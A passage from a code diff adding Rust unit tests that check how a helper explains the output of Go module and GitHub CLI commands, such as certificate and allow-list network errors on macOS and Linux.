+                "go get golang.org/x/sync@v0.10.0 2>&1 | tail -3",
+                worked(&get("mod")),
+            ),
+        ] {
+            assert!(may_show(&output), "{line}");
+            assert_eq!(sentence(line, &output, &mac).as_deref(), Some(GO), "{line}");
+            assert_eq!(sentence(line, &output, &linux(&[])), None, "{line}");
+        }
+        for output in [
+            "go: golang.org/x/text@v0.21.0: Get \"https://proxy.golang.org/x\": host is not on the allow list",
+            "go: Get \"https://proxy.golang.org/x\": x509: certificate signed by unknown authority",
+        ] {
+            assert_eq!(sentence("go mod download", &failed(output), &mac), None, "{output}");
+        }
+        // `gh` keeps its own.
+        let gh = sentence(
+            "gh pr checks 1 | head",
+            &worked("tls: failed to verify certificate: x509: OSStatus -26276"),
+            &mac,
+        );
+        assert_eq!(gh.as_deref(), Some(GH));
     }
 
     #[test]
